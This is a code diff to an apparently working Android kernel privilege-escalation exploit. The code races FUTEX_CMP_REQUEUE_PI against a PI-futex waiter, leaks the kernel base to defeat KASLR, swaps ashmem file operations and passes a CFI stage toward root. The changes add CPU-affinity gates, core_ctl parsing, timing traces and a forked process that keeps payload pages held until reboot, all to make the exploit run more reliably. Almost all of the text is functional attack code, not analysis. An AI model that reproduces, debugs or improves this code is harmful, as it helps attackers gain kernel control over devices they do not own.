+  CPU_ZERO(&restored);
+
+  errno = 0;
+  int inherited_ret = sched_getaffinity(0, sizeof(inherited), &inherited);
+  int inherited_errno = inherited_ret == 0 ? 0 : errno;
+  unsigned long long inherited_bits = inherited_ret == 0
+      ? rmg_diag_strict_affinity_mask64(&inherited) : 0;
+
+  int widen_ret = -1;
+  int widen_errno = 0;
+  int allowed_ret = -1;
+  int allowed_errno = 0;
+  unsigned long long allowed_bits = 0;
+  int restore_ret = -1;
+  int restore_errno = 0;
+  int restored_ret = -1;
+  int restored_errno = 0;
+  unsigned long long restored_bits = 0;
+
+  if (inherited_ret == 0) {
+    errno = 0;
+    widen_ret = sched_setaffinity(0, sizeof(all_cpus), &all_cpus);
+    widen_errno = widen_ret == 0 ? 0 : errno;
+    if (widen_ret == 0) {
+      errno = 0;
+      allowed_ret = sched_getaffinity(0, sizeof(allowed), &allowed);
+      allowed_errno = allowed_ret == 0 ? 0 : errno;
+      if (allowed_ret == 0)
+        allowed_bits = rmg_diag_strict_affinity_mask64(&allowed);
+    }
+
+    /* Restore even when the widened-mask read fails. This only changes the
+     * calling thread's affinity and never writes system CPU policy. */
+    errno = 0;
+    restore_ret = sched_setaffinity(0, sizeof(inherited), &inherited);
+    restore_errno = restore_ret == 0 ? 0 : errno;
+    if (restore_ret == 0) {
+      errno = 0;
+      restored_ret = sched_getaffinity(0, sizeof(restored), &restored);
+      restored_errno = restored_ret == 0 ? 0 : errno;
+      if (restored_ret == 0)
+        restored_bits = rmg_diag_strict_affinity_mask64(&restored);
+    }
+  }
+
+  int current_cpu = sched_getcpu();
+  int observer_cpu = RMG_DIAG_COW_OBSERVER_CPU;
+  int restored_matches = inherited_ret == 0 && restore_ret == 0 &&
+      restored_ret == 0 && restored_bits == inherited_bits;
+  int roles_valid = waiter_cpu >= 0 && waiter_cpu < 64 &&
+                    helper_cpu >= 0 && helper_cpu < 64 &&
+                    observer_cpu >= 0 && observer_cpu < 64 &&
+                    observer_cpu < CPU_SETSIZE &&
+                    waiter_cpu != helper_cpu &&
+                    waiter_cpu != observer_cpu &&
+                    helper_cpu != observer_cpu;
+  unsigned long long required_roles = roles_valid
+      ? (1ULL << waiter_cpu) | (1ULL << helper_cpu) |
+            (1ULL << observer_cpu)
+      : 0;
+  int roles_allowed = allowed_ret == 0 && roles_valid &&
+      (allowed_bits & required_roles) == required_roles;
+  int passed = inherited_ret == 0 && widen_ret == 0 && allowed_ret == 0 &&
+      roles_allowed && restored_matches;
+  *allowed_bits_out = allowed_bits;
+  pr_info("RMG_PI_PRE_CMP_AFFINITY inherited=%016llx/%d/%d "
+          "widen=%d/%d allowed=%016llx/%d/%d restore=%d/%d "
+          "restored=%016llx/%d/%d restored_match=%d current_cpu=%d "
+          "waiter=%d helper=%d observer=%d required_roles=%016llx "
+          "roles_allowed=%d "
+          "pass=%d\n",
+          inherited_bits, inherited_ret, inherited_errno, widen_ret,
+          widen_errno, allowed_bits, allowed_ret, allowed_errno, restore_ret,
+          restore_errno, restored_bits, restored_ret, restored_errno,
+          restored_matches, current_cpu, waiter_cpu, helper_cpu, observer_cpu,
+          required_roles, roles_allowed, passed);
+  return passed;
+}
+
+static int rmg_diag_pi_pre_cmp_read_core_ctl(
+    unsigned long long *online_mask_out,
+    unsigned long long *isolated_mask_out) {
+  static const char path[] =
+      "/sys/devices/system/cpu/cpu0/core_ctl/global_state";
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0)
+    return errno ? errno : EIO;
+
+  char buf[4096];
+  ssize_t len = read(fd, buf, sizeof(buf) - 1);
+  int read_errno = len < 0 ? (errno ? errno : EIO) : 0;
+  close(fd);
+  if (read_errno != 0)
+    return read_errno;
+  if (len <= 0)
+    return EPROTO;
+  if ((size_t)len >= sizeof(buf) - 1)
+    return EOVERFLOW;
+  buf[len] = '\0';
+
+  unsigned long long seen_cpu = 0;
+  unsigned long long seen_online = 0;
+  unsigned long long seen_isolated = 0;
+  unsigned long long online_mask = 0;
+  unsigned long long isolated_mask = 0;
+  int current_cpu = -1;
+  char *line = buf;
+  while (line != NULL && *line != '\0') {
+    char *next = strchr(line, '\n');
+    if (next != NULL)
+      *next++ = '\0';
+    while (*line == ' ' || *line == '\t' || *line == '\r')
+      line++;
+
+    char extra = '\0';
+    int parsed_cpu = -1;
+    int parsed_value = -1;
+    int parsed = 0;
+    if (strncmp(line, "CPU:", 4) == 0) {
+      parsed = sscanf(line, "CPU: %d %c", &parsed_cpu, &extra);
+      if (parsed != 1 || parsed_cpu < 0 || parsed_cpu >= 8)
+        return EPROTO;
+      unsigned long long bit = 1ULL << parsed_cpu;
+      if (seen_cpu & bit)
+        return EPROTO;
+      seen_cpu |= bit;
+      current_cpu = parsed_cpu;
+    } else if (strncmp(line, "Online:", 7) == 0) {
+      parsed = sscanf(line, "Online: %d %c", &parsed_value, &extra);
+      if (parsed != 1 || current_cpu < 0 ||
+          (parsed_value != 0 && parsed_value != 1))
+        return EPROTO;
+      unsigned long long bit = 1ULL << current_cpu;
+      if (seen_online & bit)
+        return EPROTO;
+      seen_online |= bit;
+      if (parsed_value)
+        online_mask |= bit;
+    } else if (strncmp(line, "Isolated:", 9) == 0) {
+      parsed = sscanf(line, "Isolated: %d %c", &parsed_value, &extra);
+      if (parsed != 1 || current_cpu < 0 ||
+          (parsed_value != 0 && parsed_value != 1))
+        return EPROTO;
+      unsigned long long bit = 1ULL << current_cpu;
+      if (seen_isolated & bit)
+        return EPROTO;
+      seen_isolated |= bit;
+      if (parsed_value)
+        isolated_mask |= bit;
+    }
+    line = next;
+  }
+
+  if (seen_cpu != 0xffULL || seen_online != 0xffULL ||
+      seen_isolated != 0xffULL)
+    return EPROTO;
+  *online_mask_out = online_mask;
+  *isolated_mask_out = isolated_mask;
+  return 0;
+}
+
+static int rmg_diag_pi_pre_cmp_mask_gate(void) {
+  unsigned long long allowed_mask = 0;
+  unsigned long long online_mask = 0;
+  unsigned long long isolated_mask = 0;
+  int waiter_cpu = atomic_load_explicit(&route_waiter_core,
+                                        memory_order_acquire);
+#if RMG_DIAG_PI_DYNAMIC_ROUTE_HELPER
+  int helper_cpu = __atomic_load_n(
+      &rmg_diag_pi_selected_passive_helper_cpu, __ATOMIC_ACQUIRE);
+#else
+  int helper_cpu = RMG_DIAG_PASSIVE_COW_HELPER_CORE;
+#endif
+  int affinity_pass = rmg_diag_pi_pre_cmp_affinity_gate(
+      waiter_cpu, helper_cpu, &allowed_mask);
+  int core_ctl_errno = rmg_diag_pi_pre_cmp_read_core_ctl(
+      &online_mask, &isolated_mask);
+  unsigned long long available_mask = online_mask & ~isolated_mask;
+  int current_cpu = sched_getcpu();
+#if RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER
+#if RMG_DIAG_PI_DYNAMIC_ROUTE_HELPER
+  int role_match = (waiter_cpu == CORE - 1 || waiter_cpu == CORE - 2) &&
+                   helper_cpu >= 4 && helper_cpu <= 6 &&
+                   waiter_cpu != helper_cpu &&
+                   helper_cpu != RMG_DIAG_COW_OBSERVER_CPU;
+#else
+  int role_match = (waiter_cpu == CORE - 1 || waiter_cpu == CORE - 2) &&
+                   helper_cpu == RMG_DIAG_PASSIVE_COW_HELPER_CORE &&
+                   waiter_cpu != helper_cpu;
+#endif
+  unsigned long long required_roles =
+      role_match ? (1ULL << waiter_cpu) | (1ULL << helper_cpu) : 0;
+  int core_ctl_match = core_ctl_errno == 0 && role_match &&
+      (available_mask & required_roles) == required_roles;
+#else
+  int role_match = waiter_cpu == 5 && helper_cpu == 6;
+  int core_ctl_match = core_ctl_errno == 0 && online_mask == 0xffULL &&
+      isolated_mask == 0x90ULL && available_mask == 0x6fULL;
+#endif
+#if RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER
+  int affinity_mask_match = 1;
+#else
+  int affinity_mask_match = allowed_mask == 0x6fULL;
+#endif
+  int passed = affinity_pass && affinity_mask_match && role_match &&
+               core_ctl_match;
+
+  if (passed) {
+    pr_info("RMG_PI_PRE_CMP_GATE decision=pass allowed=%016llx "
+            "affinity_pass=%d affinity_mask_match=%d "
+            "waiter_cpu=%d helper_cpu=%d current_cpu=%d core_ctl_errno=0 "
+            "online=%016llx isolated=%016llx available=%016llx "
+            "dynamic_roles=%d\n",
+            allowed_mask, affinity_pass, affinity_mask_match, waiter_cpu,
+            helper_cpu, current_cpu, online_mask, isolated_mask,
+            available_mask, RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER);
+#if RMG_DIAG_PI_STOP_BEFORE_CMP
+    char role_snapshot[176];
+    snprintf(role_snapshot, sizeof(role_snapshot),
+             "affinity=%d,online=%016llx,isolated=%016llx,available=%016llx,"
+             "corectl_errno=%d,current_cpu=%d",
+             affinity_pass, online_mask, isolated_mask, available_mask,
+             core_ctl_errno, current_cpu);
+    rmg_diag_checkpoint_text("pi-pre-cmp-role-snapshot", waiter_cpu,
+                             helper_cpu, role_snapshot);
+#endif
+  } else {
+    pr_warning("RMG_PI_PRE_CMP_GATE decision=skip allowed=%016llx "
+               "affinity_pass=%d affinity_mask_match=%d "
+               "waiter_cpu=%d helper_cpu=%d "
+               "role_match=%d current_cpu=%d core_ctl_errno=%d "
+               "online=%016llx isolated=%016llx available=%016llx "
+               "core_ctl_match=%d dynamic_roles=%d\n",
+               allowed_mask, affinity_pass, affinity_mask_match, waiter_cpu,
+               helper_cpu, role_match, current_cpu, core_ctl_errno,
+               online_mask, isolated_mask, available_mask, core_ctl_match,
+               RMG_DIAG_PI_DYNAMIC_ROUTE_WAITER);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    char reason[192];
+    snprintf(reason, sizeof(reason),
+             "affinity=%d,waiter=%d,helper=%d,corectl_errno=%d,online=%llx,isolated=%llx,available=%llx",
+             affinity_pass, waiter_cpu, helper_cpu, core_ctl_errno,
+             online_mask, isolated_mask, available_mask);
+    rmg_diag_checkpoint_text("pi-pre-cmp-mask-gate-stop", allowed_mask,
+                             online_mask, reason);
+#endif
+  }
+  return passed;
+}
+
+static void rmg_diag_pi_abort_waiter_before_cmp(void) {
+  atomic_store_explicit(&route_pre_cmp_abort, 1, memory_order_release);
+  atomic_store(&punch_consume_stop, 1);
+  long wake_ret = -1;
+  int wake_errno = 0;
+  int wake_attempts = 0;
+  for (int i = 0; i < 100 && !atomic_load(&route_done); i++) {
+    errno = 0;
+    wake_ret = futex_op(&f_wait, FUTEX_WAKE, 1, NULL, NULL, 0);
+    wake_errno = wake_ret < 0 ? errno : 0;
+    wake_attempts++;
+    if (wake_ret > 0)
+      break;
+    usleep(1000);
+  }
+  pr_info("RMG_PI_PRE_CMP_ABORT waiter_wake_ret=%ld errno=%d attempts=%d "
+          "waiter_returned=%d route_done=%d\n",
+          wake_ret, wake_errno, wake_attempts,
+          atomic_load(&waiter_futex_returned), atomic_load(&route_done));
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text("pi-pre-cmp-waiter-wake", wake_ret,
+                           (unsigned long long)wake_errno,
+                           "cmp_requeue_pi=skipped,readiness=skipped");
+#endif
+}
+#endif
 
 static int w32_setup_shm(void) {
   w32_shm_fd = (int)syscall(SYS_memfd_create, "w32shm", MFD_CLOEXEC);
@@ -1169,6 +2500,10 @@ void run_waiter32_route(void) {
   /* Check for the FOPS swap */
   int route_signal = calls > 0 && success > 0;
   if (route_signal) {
+    __atomic_store_n(&fops_backing_retention_required, 1, __ATOMIC_RELEASE);
+    retain_route_backing_if_needed();
+  }
+  if (route_signal) {
     int probe_fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
     if (probe_fd >= 0) {
       char probe_buf[8] = {0};
@@ -1224,6 +2559,9 @@ static int rmg_diag_cow_affinity_preflight(void);
 
 void run_main_route_threads(void) {
   reset_main_route_state();
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  rmg_diag_pi_timing_reset();
+#endif
   atomic_store(&route_in_handler, 0);
   atomic_store(&ghost_bug_armed, 0);
   atomic_store(&waiter_futex_returned, 0);
@@ -1236,7 +2574,7 @@ void run_main_route_threads(void) {
   __atomic_store_n(&rmg_diag_pi_dynamic_helper_cpu, -1, __ATOMIC_RELEASE);
   __atomic_store_n(&rmg_diag_pi_dynamic_consumer_cpu, -1, __ATOMIC_RELEASE);
   pr_info("RMG_PI_DYNAMIC_ROLE_REFRESH phase=post-reclaim begin=1\n");
-  if (!rmg_diag_pi_role_preflight(0)) {
+  if (!rmg_diag_pi_role_preflight(0, "post-reclaim-route")) {
     pr_warning("strict post-reclaim PI role preflight failed; stopping "
                "before route workers\n");
     rmg_diag_record_placement_error(ENODEV);
@@ -1316,6 +2654,17 @@ void run_main_route_threads(void) {
     sigaction(SIGUSR2, &sa, NULL);
   }
 
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  /* The allocator and page-seeding helpers pin their caller to CPU 0. Restore
+   * the full set allowed by the current cpuset before creating route workers,
+   * so they do not inherit that one-CPU mask and fail their role pins. */
+  rmg_diag_thread_affinity_snapshot("route_workers_parent_before_restore",
+                                    0, -1, -1, 0);
+  reset_cpu_pin();
+  rmg_diag_thread_affinity_snapshot("route_workers_parent_after_restore",
+                                    0, -1, -1, 0);
+#endif
+
   pthread_t sanitize_holder;
   f_pi_sanitize = 0;
   atomic_store(&sanitize_ready, 0);
@@ -1362,7 +2711,7 @@ void run_main_route_threads(void) {
   }
 
 #if RMG_DIAG_PI_STRICT_PLACEMENT || RMG_PI_DYNAMIC_ROLE_PLACEMENT
-  if (!rmg_diag_pi_role_preflight(1)) {
+  if (!rmg_diag_pi_role_preflight(1, "pre-requeue")) {
     pr_warning("strict PI role preflight failed; stopping before "
                "CMP_REQUEUE_PI\n");
     rmg_diag_record_placement_error(ENODEV);
@@ -1378,35 +2727,118 @@ void run_main_route_threads(void) {
 #endif
 
   usleep(100000);
-  errno = 0;
-  long requeue_ret =
-      futex_op(&f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
-  int requeue_errno = errno;
-  pr_info("CMP_REQUEUE_PI ret=%ld errno=%d (EDEADLK=%d)\n",
-          requeue_ret, requeue_errno, EDEADLK);
-
-  if (requeue_ret == -1 && requeue_errno == EDEADLK) {
-    atomic_store(&ghost_bug_armed, 1);
-    int wtid = atomic_load(&waiter_tid);
-    usleep(10000);
-    long kr = syscall(SYS_tgkill, getpid(), wtid, SIGUSR1);
-    pr_info("SIGUSR1 -> waiter tid=%d ret=%ld\n", wtid, kr);
+  int pre_cmp_gate_pass = 1;
+  int cmp_requeue_issued = 0;
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+  pre_cmp_gate_pass = rmg_diag_pi_pre_cmp_mask_gate();
+  if (!pre_cmp_gate_pass) {
+    pr_warning("pre-CMP mask gate rejected current state; "
+               "CMP_REQUEUE_PI and readiness route are skipped\n");
+    rmg_diag_pi_abort_waiter_before_cmp();
   }
+#endif
+
+#if RMG_DIAG_PI_STOP_BEFORE_CMP
+  if (pre_cmp_gate_pass) {
+    pr_warning("diagnostic stop-before-CMP is active; skipping "
+               "FUTEX_CMP_REQUEUE_PI and readiness route\n");
+    rmg_diag_pi_abort_waiter_before_cmp();
+    pre_cmp_gate_pass = 0;
+  }
+#endif
+
+  if (pre_cmp_gate_pass) {
+#if RMG_DIAG_PI_CMP_CYCLE_TRACE
+    rmg_diag_pi_cmp_cycle_snapshot("pre", 0, 0);
+#endif
+    errno = 0;
+    cmp_requeue_issued = 1;
+    long requeue_ret = futex_op(&f_wait, FUTEX_CMP_REQUEUE_PI, 1,
+                                (void *)1, &f_pi_target, 0);
+    int requeue_errno = errno;
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+    atomic_store_explicit(&rmg_diag_pi_cmp_return_us,
+                          rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
+    pr_info("CMP_REQUEUE_PI ret=%ld errno=%d (EDEADLK=%d)\n",
+            requeue_ret, requeue_errno, EDEADLK);
+#if RMG_DIAG_PI_CMP_CYCLE_TRACE
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+    atomic_store_explicit(&rmg_diag_pi_post_snapshot_start_us,
+                          rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
+    rmg_diag_pi_cmp_cycle_snapshot("post", requeue_ret, requeue_errno);
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+    atomic_store_explicit(&rmg_diag_pi_post_snapshot_end_us,
+                          rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
+#endif
+
+#if RMG_DIAG_PI_STOP_AFTER_CMP
+    atomic_store_explicit(&route_pre_cmp_abort, 1, memory_order_release);
+    atomic_store(&punch_consume_stop, 1);
+    atomic_store(&ghost_bug_armed, 0);
+    pr_warning("diagnostic stop-after-CMP is active; skipping SIGUSR1 and "
+               "the readiness route; waiter will exit by timeout\n");
+    pre_cmp_gate_pass = 0;
+#else
+    if (requeue_ret == -1 && requeue_errno == EDEADLK) {
+#if RMG_DIAG_PI_ABORT_ON_EDEADLK
+      atomic_store_explicit(&route_pi_cycle_abort, 1, memory_order_release);
+      atomic_store(&ghost_bug_armed, 0);
+      pr_warning("CMP_REQUEUE_PI returned EDEADLK; suppressing SIGUSR1 and "
+                 "readiness overlay until the futex waiter times out\n");
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+      rmg_diag_checkpoint("pi-ededlk-route-disarmed", requeue_errno, 0);
+#endif
+#else
+      atomic_store(&ghost_bug_armed, 1);
+      int wtid = atomic_load(&waiter_tid);
+      usleep(10000);
+#if RMG_DIAG_PI_CMP_CYCLE_TRACE
+      /* The post-CMP snapshot is taken before this delay. Capture the PI
+       * owner again after the delay but before SIGUSR1, so a later run can
+       * distinguish a transition during the quiet interval from one after
+       * the waiter is signaled. */
+      rmg_diag_pi_cmp_cycle_snapshot("pre-sig", requeue_ret, requeue_errno);
+#endif
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+      atomic_store_explicit(&rmg_diag_pi_tgkill_before_us,
+                            rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
+      long kr = syscall(SYS_tgkill, getpid(), wtid, SIGUSR1);
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+      atomic_store_explicit(&rmg_diag_pi_tgkill_after_us,
+                            rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
+      pr_info("SIGUSR1 -> waiter tid=%d ret=%ld\n", wtid, kr);
+#endif
+    }
+#endif
 
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
-  /* Save the syscall result after signaling, so durable I/O does not delay
-   * the wake that exercises the requeue-waiter path. */
-  char requeue_result_text[80];
-  snprintf(requeue_result_text, sizeof(requeue_result_text),
-           "ret=%ld,errno=%d,target=waiter_thread", requeue_ret,
-           requeue_errno);
-  unsigned long long requeue_value =
-      requeue_ret < 0 ? (unsigned long long)(-requeue_ret)
-                      : (unsigned long long)requeue_ret;
-  rmg_diag_checkpoint_text("cmp-requeue-pi-result", requeue_value,
-                           (unsigned long long)requeue_errno,
-                           requeue_result_text);
+    /* Save the syscall result after signaling, so durable I/O does not delay
+     * the wake that exercises the requeue-waiter path. */
+    char requeue_result_text[80];
+    snprintf(requeue_result_text, sizeof(requeue_result_text),
+             "ret=%ld,errno=%d,target=waiter_thread", requeue_ret,
+             requeue_errno);
+    unsigned long long requeue_value =
+        requeue_ret < 0 ? (unsigned long long)(-requeue_ret)
+                        : (unsigned long long)requeue_ret;
+    rmg_diag_checkpoint_text("cmp-requeue-pi-result", requeue_value,
+                             (unsigned long long)requeue_errno,
+                             requeue_result_text);
+#if RMG_DIAG_PI_STOP_AFTER_CMP
+    rmg_diag_checkpoint_text(
+        "pi-stop-after-cmp", requeue_value,
+        (unsigned long long)requeue_errno,
+        "readiness_signal=skipped,readiness=skipped");
 #endif
+#endif
+  } else {
+    pr_info("CMP_REQUEUE_PI skipped by pre-CMP gate\n");
+  }
 
   while (!atomic_load(&route_done)) {
     if (atomic_exchange(&pipe_prepare_request, 0)) {
@@ -1422,12 +2854,27 @@ void run_main_route_threads(void) {
     usleep(10000);
   }
 
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  rmg_diag_pi_timing_log();
+#endif
+
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+  if (!pre_cmp_gate_pass) {
+    int waiter_join = pthread_join(waiter, NULL);
+    int consumer_join = pthread_join(consumer, NULL);
+    pr_info("RMG_PI_ROUTE_ABORT joins waiter=%d consumer=%d cmp_called=%d\n",
+            waiter_join, consumer_join, cmp_requeue_issued);
+  }
+#endif
+
   atomic_store(&sanitize_ready, 2);
   pthread_join(sanitize_holder, NULL);
 }
 
 static pid_t spawn_allocation_keeper(void) {
-  pid_t child = SYSCHK(fork());
+  pid_t child = fork();
+  if (child < 0)
+    return -1;
   if (child != 0) {
     return child;
   }
@@ -1460,6 +2907,38 @@ static pid_t spawn_allocation_keeper(void) {
   for (;;) {
     syscall(SYS_nanosleep, &hold, NULL);
   }
+}
+
+static pid_t allocation_keeper_pid;
+
+static void hold_backing_in_current_process(void) {
+  static const char message[] =
+      "RMG backing keeper fork failed; payload held until reboot\n";
+  syscall(SYS_write, STDERR_FILENO, message, sizeof(message) - 1);
+
+  struct timespec hold = {
+    .tv_sec = 86400,
+    .tv_nsec = 0,
+  };
+  for (;;) {
+    syscall(SYS_nanosleep, &hold, NULL);
+  }
+}
+
+void retain_route_backing_if_needed(void) {
+  int exploit_ok = atomic_load(&cfi_stage_done) && root_child_done;
+  int retention_needed = cfi_dirty_seen ||
+      __atomic_load_n(&fops_backing_retention_required, __ATOMIC_ACQUIRE);
+  if ((!exploit_ok && !retention_needed) || allocation_keeper_pid > 0)
+    return;
+
+  allocation_keeper_pid = spawn_allocation_keeper();
+  if (allocation_keeper_pid < 0)
+    hold_backing_in_current_process();
+
+  static const char message[] =
+      "RMG backing keeper started; reboot releases retained pages\n";
+  syscall(SYS_write, STDERR_FILENO, message, sizeof(message) - 1);
 }
 
 #if RMG_DIAG_COW_REQUIRE_CPUS_67 || RMG_DIAG_COW_ROLE_AWARE_PREFLIGHT
@@ -1835,26 +3314,28 @@ static int rmg_diag_cow_affinity_preflight(void) {
   errno = 0;
   int restored_ret = sched_getaffinity(0, sizeof(restored), &restored);
   int restored_errno = restored_ret == 0 ? 0 : errno;
-  int restored_matches = restore_ret == 0 && restored_ret == 0;
-  if (restored_matches) {
+  int restored_mask_matches = restore_ret == 0 && restored_ret == 0;
+  if (restored_mask_matches) {
     for (int cpu = 0; cpu < CPU_SETSIZE; cpu++) {
       if (CPU_ISSET(cpu, &inherited) != CPU_ISSET(cpu, &restored)) {
-        restored_matches = 0;
+        restored_mask_matches = 0;
         break;
       }
     }
   }
 
+  int restored_matches = restored_mask_matches;
+
   pr_info("RMG_COW_CPU_PREFLIGHT inherited=%016llx allowed=%016llx "
           "allowed_errno=%d mode=%s required_ready=%d "
           "cpu6=%d cpu7=%d observer_cpu=%d "
           "strict_roles=%d strict_pin_tests=%d "
-          "restore=%d/%d verify=%d/%d restored=%016llx match=%d\n",
+          "restore=%d/%d verify=%d/%d restored=%016llx "
+          "match=%d\n",
           inherited_bits, allowed_bits, allowed_errno, requirement_mode,
-          required_cpus_ready, cpu6_allowed,
-          cpu7_allowed, observer_cpu_available, strict_roles_allowed,
-          strict_pin_tests, restore_ret, restore_errno,
-          restored_ret, restored_errno,
+          required_cpus_ready, cpu6_allowed, cpu7_allowed,
+          observer_cpu_available, strict_roles_allowed, strict_pin_tests,
+          restore_ret, restore_errno, restored_ret, restored_errno,
           restored_ret == 0 ? rmg_diag_affinity_mask64(&restored) : 0,
           restored_matches);
 
@@ -1894,7 +3375,7 @@ int run_exploit(int argc, char **argv) {
 #endif
 
 #if RMG_DIAG_PI_STRICT_PLACEMENT || RMG_PI_DYNAMIC_ROLE_PLACEMENT
-  if (!rmg_diag_pi_role_preflight(0)) {
+  if (!rmg_diag_pi_role_preflight(0, "payload-entry")) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("pi-role-preflight-stop", 0, ENODEV);
 #endif
@@ -1937,7 +3418,23 @@ int run_exploit(int argc, char **argv) {
   log_startup_context();
   init_ashmem_path();
 
+#if RMG_DIAG_PI_WAITER_PIN_EXACT
+  int selected_waiter_core =
+      rmg_diag_select_exact_waiter_cpu("payload-entry");
+  if (selected_waiter_core < 0) {
+    int placement_errno = errno ? errno : EINVAL;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-waiter-pin-payload-stop", CORE,
+                        placement_errno);
+#endif
+    pr_warning("no eligible big-core waiter is available at payload entry; "
+               "stopping before KASLR errno=%d\n",
+               placement_errno);
+    return 42;
+  }
+#else
   pin_to_core(CORE);
+#endif
   if (!slide_leak_kernel_base()) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("kaslr-failed", 0, 0);
@@ -2005,8 +3502,48 @@ int run_exploit(int argc, char **argv) {
   }
 #endif
 
+#if RMG_DIAG_PI_WAITER_PIN_EXACT
+  int route_parent_core = atomic_load_explicit(
+      &rmg_diag_pi_exact_waiter_cpu, memory_order_acquire);
+  if (route_parent_core < 0 ||
+      !rmg_diag_pin_exact_cpu(route_parent_core, "route_parent")) {
+    int unavailable_core = route_parent_core;
+    int placement_errno = errno ? errno : EINVAL;
+    int refreshed_core =
+        rmg_diag_select_exact_waiter_cpu("route-parent-refresh");
+    if (refreshed_core >= 0) {
+      route_parent_core = refreshed_core;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+      rmg_diag_checkpoint("pi-waiter-pin-route-refresh", unavailable_core,
+                          refreshed_core);
+#endif
+      pr_warning("selected waiter CPU %d became unavailable before reclaim; "
+                 "refreshed to CPU %d\n", unavailable_core,
+                 route_parent_core);
+    } else {
+      int refresh_errno = errno ? errno : ENODEV;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+      rmg_diag_checkpoint("pi-waiter-pin-route-stop", unavailable_core,
+                          refresh_errno);
+#endif
+      pr_warning("selected waiter CPU %d became unavailable before reclaim; "
+                 "refresh failed errno=%d original=%d; stopping\n",
+                 unavailable_core, refresh_errno, placement_errno);
+      return 42;
+    }
+  }
+#else
   pin_to_core(CORE);
+#endif
+#if defined(RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE) && \
+    RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE
+  rmg_diag_pi_log_boundary_context("before-kernel-page-prepare");
+#endif
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
+#if defined(RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE) && \
+    RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE
+  rmg_diag_pi_log_boundary_context("after-kernel-page-prepare");
+#endif
 #if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
     RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
   if (page_base)
@@ -2017,8 +3554,33 @@ int run_exploit(int argc, char **argv) {
     pr_warning("route craft fd matrix build failed\n");
     return 1;
   }
+#if defined(RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE) && \
+    RMG_DIAG_PI_AFFINITY_CONTEXT_TRACE
+  rmg_diag_pi_log_boundary_context("after-route-craft");
+#endif
 
-#if RMG_DIAG_STRICT_ROLE_PLACEMENT
+#if RMG_DIAG_PI_WAITER_PIN_EXACT
+  /* Page preparation can change this thread's effective affinity. Select
+   * again at the route boundary so the waiter inherits a core that is
+   * actually eligible immediately before the PI requeue path. */
+  int route_waiter_core =
+      rmg_diag_select_exact_waiter_cpu("pre-cmp-route-boundary");
+  if (route_waiter_core < 0) {
+    int placement_errno = errno ? errno : EINVAL;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-waiter-pin-pre-cmp-stop", CORE,
+                        placement_errno);
+#endif
+    pr_warning("no eligible big-core waiter remained after route "
+               "preparation; stopping before CMP_REQUEUE_PI errno=%d\n",
+               placement_errno);
+    return 42;
+  }
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pi-waiter-pin-pre-cmp-ready", route_waiter_core,
+                      sched_getcpu());
+#endif
+#elif RMG_DIAG_STRICT_ROLE_PLACEMENT
   if (!rmg_diag_widen_and_pin_exact_cpu(RMG_PI_ROLE_WAITER_CPU,
                                          "route_waiter_parent")) {
     int placement_errno = errno ? errno : EINVAL;
@@ -2035,6 +3597,11 @@ int run_exploit(int argc, char **argv) {
   }
   for (int attempt = 1; attempt <= 1; attempt++) {
     int triggered = app_trigger_fops_slide_route();
+    if (triggered) {
+      __atomic_store_n(&fops_backing_retention_required, 1,
+                       __ATOMIC_RELEASE);
+      retain_route_backing_if_needed();
+    }
     int verified = triggered && try_cfi_stage();
     pr_info("app fops slide attempt=%d/1 triggered=%d verified=%d "
             "step=%d errno=%d\n",
@@ -2044,7 +3611,11 @@ int run_exploit(int argc, char **argv) {
     }
   }
 #else
-#if defined(RMG_DIAG_FDSET_PREFLIGHT_ONLY) && \
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+  /* The pre-CMP gate is specific to the pthread waiter and must not be
+   * bypassed by selecting the separate compat waiter32 route. */
+  run_main_route_threads();
+#elif defined(RMG_DIAG_FDSET_PREFLIGHT_ONLY) && \
     RMG_DIAG_FDSET_PREFLIGHT_ONLY
